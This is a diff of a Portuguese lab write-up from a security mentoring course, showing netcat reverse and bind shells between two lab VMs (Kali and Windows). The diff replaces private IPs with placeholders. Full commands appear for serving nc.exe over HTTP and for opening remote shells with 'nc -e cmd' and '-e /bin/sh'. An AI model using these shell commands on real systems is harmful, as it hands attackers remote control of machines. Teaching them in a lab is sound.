@@ -15,10 +15,10 @@ Usar o laboratório montado no [Lab 01](../2026-mentoria-01-ambiente-de-laborato
 
 | VM | Papel no lab | IP | Rede |
 | --- | --- | --- | --- |
-| Kali Mentoria | Atacante (e, na inversão, vítima) | 192.168.1.13 | Bridged |
-| Windows mentoria | Vítima (e, na inversão, atacante) | 192.168.1.15 | Bridged |
+| Kali Mentoria | Atacante (e, na inversão, vítima) | `<IP-do-Kali>` | Bridged |
+| Windows mentoria | Vítima (e, na inversão, atacante) | `<IP-do-Windows>` | Bridged |
 
-As duas VMs estavam na mesma rede local (192.168.1.0/24), o que permite a conexão direta entre elas. No Lab 01 o Windows estava em NAT; para esta aula ele precisou ficar na mesma rede do Kali. O IP 192.168.1.15, com gateway 192.168.1.1, confirma que ele estava em bridged.
+As duas VMs estavam na mesma rede local, o que permite a conexão direta entre elas. No Lab 01 o Windows estava em NAT; para esta aula ele precisou ficar na mesma rede do Kali. O Windows recebeu um IP na mesma faixa do Kali, com gateway `<gateway>`, o que confirma que ele estava em bridged.
 
 Ferramentas: `netcat` (o comando `nc`, já incluído no Kali), `nc.exe` (a versão para Windows, que o Kali traz em `/usr/share/windows-resources/binaries/`) e o módulo `http.server` do Python.
 
@@ -48,7 +48,7 @@ cp /usr/share/windows-resources/binaries/nc.exe .
 python -m http.server 9000
 ```
 
-No navegador do Windows, acessei `http://192.168.1.13:9000` e baixei o `nc.exe`. O log do servidor no Kali registrou cada pedido, inclusive o download (`"GET /nc.exe HTTP/1.1" 200`). Ao terminar, encerrei o servidor com `Ctrl+C`.
+No navegador do Windows, acessei `http://<IP-do-Kali>:9000` e baixei o `nc.exe`. O log do servidor no Kali registrou cada pedido, inclusive o download (`"GET /nc.exe HTTP/1.1" 200`). Ao terminar, encerrei o servidor com `Ctrl+C`.
 
 ### 3. Reverse shell
 
@@ -61,10 +61,10 @@ No reverse shell, **a vítima inicia a conexão** em direção ao atacante. Por 
 nc -nlvp 4444
 
 # 2. Windows: conecta no Kali e entrega o seu interpretador de comandos
-nc.exe 192.168.1.13 4444 -e cmd
+nc.exe <IP-do-Kali> 4444 -e cmd
 ```
 
-O Kali recebeu `connect to [192.168.1.13] from (UNKNOWN) [192.168.1.15]` e, logo em seguida, o prompt do Windows (`Microsoft Windows [Version 10.0.19045.2006]`). A partir daí, cada comando digitado no Kali rodava no Windows.
+O Kali recebeu `connect to [<IP-do-Kali>] from (UNKNOWN) [<IP-do-Windows>]` e, logo em seguida, o prompt do Windows (`Microsoft Windows [Version 10.0.19045.2006]`). A partir daí, cada comando digitado no Kali rodava no Windows.
 
 **Invertendo: Windows atacante, Kali vítima**
 
@@ -73,7 +73,7 @@ O Kali recebeu `connect to [192.168.1.13] from (UNKNOWN) [192.168.1.15]` e, logo
 nc.exe -nlvp 4444
 
 # 2. Kali: conecta no Windows e entrega o shell
-nc 192.168.1.15 4444 -e /bin/sh
+nc <IP-do-Windows> 4444 -e /bin/sh
 ```
 
 No Windows, o `whoami` respondeu `kali` e o `pwd` respondeu `/home/kali`: sinal de que os comandos estavam rodando do outro lado, no Kali.
@@ -89,7 +89,7 @@ No bind shell é o contrário: **a vítima abre a porta** já ligada ao interpre
 nc.exe -nlvp 10000 -e cmd
 
 # 2. Kali: conecta
-nc 192.168.1.15 10000
+nc <IP-do-Windows> 10000
 ```
 
 **Invertendo: Kali vítima, Windows atacante**
@@ -99,7 +99,7 @@ nc 192.168.1.15 10000
 nc -nlvp 10000 -e /bin/bash
 
 # 2. Windows: conecta
-nc.exe 192.168.1.13 10000
+nc.exe <IP-do-Kali> 10000
 ```
 
 Nos dois casos, o atacante recebeu o shell da outra máquina.
